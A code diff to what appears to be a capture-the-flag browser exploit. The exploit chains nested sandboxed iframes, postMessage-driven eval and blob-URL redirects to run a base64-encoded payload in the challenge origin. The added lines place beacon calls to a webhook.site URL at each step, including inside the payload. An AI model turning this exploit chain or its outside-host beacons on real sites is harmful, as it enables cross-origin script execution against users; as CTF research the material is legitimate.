@@ -28,6 +28,9 @@
         }
 
         const sleep = d => new Promise(r => setTimeout(r, d));
+const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step='+m)}catch(e){}};
+        B('start');
+
 
         var ifr1 = document.createElement('iframe');
         ifr1.src = 'https://sbx-aaa.ctf.openpandora.tech:18443/shim.html?o=' + encodeURIComponent(window.origin);
@@ -44,7 +47,9 @@
             ifr1.contentWindow.postMessage({ body: `<script>onmessage=e=>eval(e.data);<\/script><iframe onload=top.postMessage('loaded','*')>`, mimeType: 'text/html', sandbox: ['allow-same-origin', 'allow-same-origin', 'allow-scripts', 'allow-top-navigation'] }, '*');
         }
 
+        B('s1');
         await formsg('loaded');
+        B('s2');
         const deepIfr = ifr1.contentWindow[0][0]
 
         /**
@@ -75,7 +80,9 @@
         open(longUrl, 'deepIframe');
         
         
+        B('s3');
         await formsg('loaded');
+        B('s4');
         await sleep(1000);
         
         /**
@@ -84,6 +91,7 @@
          * and redirect top window to it.
          */
 
+        B('s5');
         shimIfr.postMessage(`top[0][0][0][0].eval(\`top.location = URL.createObjectURL(new Blob(['<script>eval(atob("${btoa("(" + POC + ")()")}"))<\/script>'], {type: 'text/html'}))\`)`, '*');
 
         /** Steps 6, 10 execute the following:
@@ -96,11 +104,15 @@
 
         function POC() {
             const sleep = d => new Promise(r => setTimeout(r, d));
+const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step='+m)}catch(e){}};
+        B('start');
+
             /* Step 6 */
             onload = async () => {
                 var x = document.createElement('iframe');
                 x.src = 'https://ctf.openpandora.tech:18443/#file-87ebbc317d687eeff47403603cc6dfb9b7d6c817'
                 document.body.appendChild(x);
+                B('poc6');
                 await sleep(1000);
                 /* Step 7 */
                 top[0][0][0].location = URL.createObjectURL(new Blob(['<script>top.postMessage(location.ancestorOrigins[0],"*")<\/script>'], { type: 'text/html' }));
@@ -109,6 +121,7 @@
             onmessage = e => {
                 /* Step 8 */
                 if (e.data.includes?.('sbx-')) {
+                    B('poc8');
                     var x = document.createElement('iframe');
                     x.src = e.data + '/shim.html?o=' + encodeURIComponent(window.origin);
                     document.body.appendChild(x);
